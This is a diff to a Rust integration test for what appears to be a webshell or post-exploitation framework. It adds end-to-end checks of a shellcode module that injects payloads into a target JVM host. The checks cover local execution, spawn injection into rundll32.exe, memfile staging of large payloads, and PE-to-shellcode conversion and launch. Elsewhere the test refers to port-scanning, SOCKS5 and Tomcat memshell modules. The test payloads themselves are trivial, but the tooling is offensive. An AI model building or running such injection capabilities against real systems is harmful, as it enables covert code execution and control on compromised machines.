@@ -181,6 +181,7 @@ async fn jdk_matrix_probe() {
         ("screen", "info", json!({})),
         ("portscan", "info", json!({})),
         ("socks5", "info", json!({})),
+        ("shellcode", "info", json!({})),
     ];
     for (module, method, args) in base_calls {
         let name = format!("{module}.{method}");
@@ -428,6 +429,138 @@ async fn jdk_matrix_probe() {
     let _ = invoke(&driver, &client, "fileman", "delete", json!({"path": zdir})).await;
     let _ = invoke(&driver, &client, "fileman", "delete", json!({"path": zarc})).await;
     let _ = invoke(&driver, &client, "fileman", "delete", json!({"path": zout})).await;
+
+    // Shellcode module end-to-end: shared native asset upload, local/spawn injection and
+    // memfile staging for large payloads (all through the running target JVM).
+    {
+        let sc_info = invoke(&driver, &client, "shellcode", "info", json!({})).await;
+        let info_ok = sc_info
+            .as_ref()
+            .map(|v| v["success"] == true && v["supported"] == true)
+            .unwrap_or(false);
+        let sc_local = invoke(
+            &driver,
+            &client,
+            "shellcode",
+            "local",
+            json!({"shellcodeHex": "C3", "waitMs": 200}),
+        )
+        .await;
+        let local_ok = sc_local
+            .as_ref()
+            .map(|v| v["success"] == true)
+            .unwrap_or(false);
+        let sc_spawn = invoke(
+            &driver,
+            &client,
+            "shellcode",
+            "run",
+            json!({
+                "shellcodeHex": "C3",
+                "type": "spawn",
+                "excuteFile": r"C:\Windows\System32\rundll32.exe",
+                "readWaitTime": 200,
+                "terminate": true
+            }),
+        )
+        .await;
+        let spawn_ok = sc_spawn
+            .as_ref()
+            .map(|v| v["success"] == true)
+            .unwrap_or(false);
+        report(
+            "shellcode.info_local_spawn",
+            info_ok && local_ok && spawn_ok,
+            format!(
+                "info={} local={} spawn={}",
+                sc_info.map(|v| summarize(&v)).unwrap_or_else(|e| e),
+                sc_local.map(|v| summarize(&v)).unwrap_or_else(|e| e),
+                sc_spawn.map(|v| summarize(&v)).unwrap_or_else(|e| e)
+            ),
+        );
+
+        // >64KB payload: driver stages it on the target as a memfile (chunked fileman write).
+        let mut big = vec![0x90u8; 120 * 1024];
+        big[0] = 0xC3;
+        let big_hex: String = big.iter().map(|b| format!("{b:02x}")).collect();
+        let sc_mem = invoke(
+            &driver,
+            &client,
+            "shellcode",
+            "local",
+            json!({"shellcodeHex": big_hex, "waitMs": 200}),
+        )
+        .await;
+        let mem_ok = sc_mem
+            .as_ref()
+            .map(|v| v["success"] == true && v["shellcodeSize"] == 122880)
+            .unwrap_or(false);
+        report(
+            "shellcode.memfile_large_payload",
+            mem_ok,
+            format!(
+                "res={}",
+                sc_mem.map(|v| summarize(&v)).unwrap_or_else(|e| e)
+            ),
+        );
+
+        // Optional PE conversion + spawn (set WSNEXT_PROBE_PE to a local PE64 exe path).
+        if let Ok(pe_path) = std::env::var("WSNEXT_PROBE_PE") {
+            match std::fs::read(&pe_path) {
+                Ok(pe_bytes) => {
+                    let pe_b64 = ws_core::encoding::b64_encode(&pe_bytes);
+                    let conv = invoke(
+                        &driver,
+                        &client,
+                        "shellcode",
+                        "peToShellcode",
+                        json!({"peBase64": pe_b64}),
+                    )
+                    .await;
+                    let conv_ok = conv
+                        .as_ref()
+                        .map(|v| v["success"] == true && v["shellcodeBase64"].is_string())
+                        .unwrap_or(false);
+                    let run = if conv_ok {
+                        invoke(
+                            &driver,
+                            &client,
+                            "shellcode",
+                            "run",
+                            json!({
+                                "peBase64": pe_b64,
+                                "type": "spawn",
+                                "excuteFile": r"C:\Windows\System32\rundll32.exe",
+                                "readWaitTime": 2000,
+                                "terminate": true
+                            }),
+                        )
+                        .await
+                    } else {
+                        Err("conversion failed".to_string())
+                    };
+                    let run_ok = run
+                        .as_ref()
+                        .map(|v| v["success"] == true && v["convertedFrom"] == "pe")
+                        .unwrap_or(false);
+                    report(
+                        "shellcode.pe_convert_spawn",
+                        conv_ok && run_ok,
+                        format!(
+                            "conv={} run={}",
+                            conv.map(|v| summarize(&v)).unwrap_or_else(|e| e),
+                            run.map(|v| summarize(&v)).unwrap_or_else(|e| e)
+                        ),
+                    );
+                }
+                Err(e) => report(
+                    "shellcode.pe_convert_spawn",
+                    false,
+                    format!("cannot read {pe_path}: {e}"),
+                ),
+            }
+        }
+    }
 
     // Optional self-developed Tomcat memshell lifecycle (set WSNEXT_PROBE_MEMSHELL=1).
     if std::env::var("WSNEXT_PROBE_MEMSHELL").ok().as_deref() == Some("1") {
